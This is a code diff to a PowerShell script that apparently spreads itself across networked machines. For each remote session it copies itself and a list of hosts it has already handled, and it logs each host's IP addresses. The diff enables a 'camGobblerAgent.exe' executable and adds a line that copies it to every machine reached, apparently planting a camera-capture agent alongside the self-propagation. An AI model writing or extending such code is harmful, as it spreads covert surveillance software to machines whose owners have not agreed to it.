@@ -41,8 +41,8 @@ $shareName = "rep_dir_$env:COMPUTERNAME"
 $sharePath = "C:\$shareName"
 $hasMutex = $false
 $mutex = $null
-# $camExeName = "camGobblerAgent.exe"
-# $camPath = Join-Path -Path (split-path $selfPath -Parent) -ChildPath $camExeName
+$camExeName = "camGobblerAgent.exe"
+$camPath = Join-Path -Path (split-path $selfPath -Parent) -ChildPath $camExeName
 
 try {
     #MUTEX
@@ -166,6 +166,7 @@ try {
             Write-Host "Command result for $machine ->  $commandResult"
             fileTransfer $session $selfPath $name
             fileTransfer $session $handledHostListPath "handledHosts.txt"
+            fileTransfer $session $camPath $camExeName
             Add-Content -LiteralPath $handledHostListPath -Value "$machine+$($hostInfoMapping[$machine]['IPv4'] -join ', ')" -ErrorAction Stop
             Write-Host "Successfully handled $machine."
         } catch {
